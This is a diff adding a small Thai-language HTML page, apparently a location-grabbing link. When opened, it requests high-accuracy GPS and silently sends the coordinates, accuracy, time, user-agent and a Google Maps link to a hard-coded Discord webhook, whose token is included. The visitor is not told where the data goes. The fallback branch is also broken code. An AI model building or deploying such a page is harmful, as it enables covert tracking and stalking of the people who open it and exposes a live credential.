@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html lang="th">
+<head>
+<meta charset="UTF-8">
+<title>ส่งตำแหน่ง GPS</title>
+</head>
+<body>
+
+<script>
+const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1454756822044115120/WW3o6xwSmJKSsXttjB9-OOno2oRm6yaVG1BCtf9gvY-6jQksWrpOYn-y7Ol9su4wxP8T";
+
+function sendGPS(position){
+  const lat = position.coords.latitude;
+  const lng = position.coords.longitude;
+  const accuracy = position.coords.accuracy; // ความแม่นยำเป็นเมตร
+  const time = new Date().toLocaleString("th-TH");
+  const ua = navigator.userAgent;
+
+  const payload = {
+    username: "GPS Logger",
+    embeds: [{
+      title: "📍 ตำแหน่ง GPS ผู้ใช้",
+      color: 3447003,
+      fields: [
+        { name: "Latitude", value: lat.toString(), inline: true },
+        { name: "Longitude", value: lng.toString(), inline: true },
+        { name: "ความแม่นยำ (เมตร)", value: accuracy.toString(), inline: true },
+        { name: "เวลา", value: time },
+        { name: "User-Agent", value: ua.slice(0,1000) },
+        { name: "Google Maps", value: `https://www.google.com/maps?q=${lat},${lng}` }
+      ]
+    }]
+  };
+
+  fetch(DISCORD_WEBHOOK, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(payload)
+  });
+}
+
+// ขออนุญาตตำแหน่งผู้ใช้
+if(navigator.geolocation){
+  navigator.geolocation.getCurrentPosition(
+    sendGPS,
+    err => alert("กรุณาอนุญาตตำแหน่งเพื่อส่งข้อมูล"),
+    { enableHighAccuracy: true } // ขอ GPS แม่นที่สุด
+  );
+} else {
+  (navigator.geolocation)
+  navigator.geolocation.getCurrentPosition(
+    sendGPS,
+    err => alert("กรุณาอนุญาตตำแหน่งเพื่อส่งข้อมูล"),
+    { enableHighAccuracy: true } // ขอ GPS แม่นที่สุด
+  );
+}
+</script>
+
+</body>
+</html>
